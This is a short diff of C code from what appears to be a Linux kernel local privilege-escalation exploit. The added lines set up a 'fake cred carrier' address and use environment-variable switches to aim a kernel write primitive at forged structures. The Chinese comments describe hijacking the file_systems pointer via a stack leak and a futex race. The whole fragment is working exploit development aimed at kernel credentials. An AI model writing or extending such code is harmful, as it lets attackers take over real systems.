@@ -1420,6 +1420,7 @@ static void pin_cpu(int cpu)
 }
 
 static volatile uint64_t g_stack_base;
+static volatile uint64_t g_cred_addr;   /* A239: fake cred carrier address */
 /* ★A195: 时间埋点（CLOCK_MONOTONIC 毫秒），用于定位 W 进 futex → RQ1 的真实间隔 */
 static volatile unsigned long long g_t0_ms, g_t_wq;
 static unsigned long long now_ms(void)
@@ -2483,6 +2484,10 @@ static int run_stage(uint64_t pc, uint64_t right)
      * 用途：让写入值本身是栈上的假结构体地址 ⇒ file_systems = pc 即指向我们的假结构体 */
     { const char *_ps = getenv("G12_R1_PC_SB");
       if (_ps && _ps[0]) g_pc = g_stack_base + (uint64_t)strtoull(_ps, NULL, 0); }
+    { const char *_pc2 = getenv("G12_R1_PC_CUR");   /* A239: pc = g_cur + off */
+      if (_pc2 && _pc2[0]) g_pc = g_cur + (uint64_t)strtoull(_pc2, NULL, 0); }
+    { const char *_rc2 = getenv("G12_R1_RIGHT_CRED");   /* A239: right = fake cred carrier address */
+      if (_rc2 && _rc2[0]) g_right = g_cred_addr; }
     { const char *_tsb = getenv("G12_TASK_SB");   /* \u2605A230: \u5fc5\u987b\u5728\u6808\u6cc4\u6f0f\u4e4b\u540e\u624d\u80fd\u7b97\uff08main \u91cc g_stack_base \u8fd8\u662f 0\uff09 */
       if (_tsb && _tsb[0]) g_task = g_stack_base + (uint64_t)strtoull(_tsb, NULL, 0); }
     g_zero_val  = g_stack_base + 0x200;
